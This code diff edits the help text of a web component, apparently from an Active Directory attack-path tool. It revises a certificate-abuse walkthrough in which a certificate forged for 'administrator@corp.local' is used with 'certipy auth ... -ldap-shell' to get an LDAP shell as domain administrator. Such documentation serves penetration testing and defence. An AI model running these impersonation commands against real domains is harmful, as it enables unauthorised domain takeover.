@@ -34,10 +34,11 @@ const LinuxAbuse: FC = () => {
                     -upn 'administrator@corp.local' -application-policies '1.3.6.1.5.5.7.3.2'`}
             </CodeController>
             <Typography variant='body2'>
-                <b>Step 2</b>: Request a ticket granting ticket (TGT) from the domain using the certificate obtained in
-                Step 1:
+                <b>Step 2</b>: Authenticate as the target principal over Schannel using the certificate obtained in Step
+                1 (PKINIT fails when the template retains a non-authentication EKU such as Server Authentication,
+                whereas Schannel honors the injected Client Authentication application policy):
             </Typography>
-            <Typography component={'pre'}>{'certipy auth -pfx administrator.pfx -dc-ip 10.0.0.100'}</Typography>
+            <Typography component={'pre'}>{'certipy auth -pfx administrator.pfx -dc-ip 10.0.0.100 -ldap-shell'}</Typography>
         </>
     );
 };
